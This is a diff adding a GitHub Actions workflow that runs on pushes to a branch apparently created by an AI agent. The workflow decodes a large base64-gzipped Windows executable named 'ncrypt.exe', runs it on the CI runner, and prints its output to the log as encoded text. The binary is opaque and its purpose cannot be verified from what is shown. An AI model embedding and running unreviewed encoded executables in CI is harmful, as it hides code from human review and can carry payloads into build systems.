@@ -1,0 +1,66 @@
+name: probe-com
+on:
+  push:
+    branches: [claude/project-thread-7t22ef]
+    paths: ['.github/workflows/probe-com.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: ncrypt
+        if: always()
+        shell: bash
+        run: |
+          base64 -d <<'B64' | gunzip > ncrypt.exe
+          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
+          B64
+          set +e
+          timeout 60 ./ncrypt.exe < /dev/null > ncrypt.txt
+          echo "exit=$?"
+          sha256sum ncrypt.txt
+          echo BEGIN-ncrypt
+          gzip -9c ncrypt.txt | base64 -w 4000
+          echo END-ncrypt
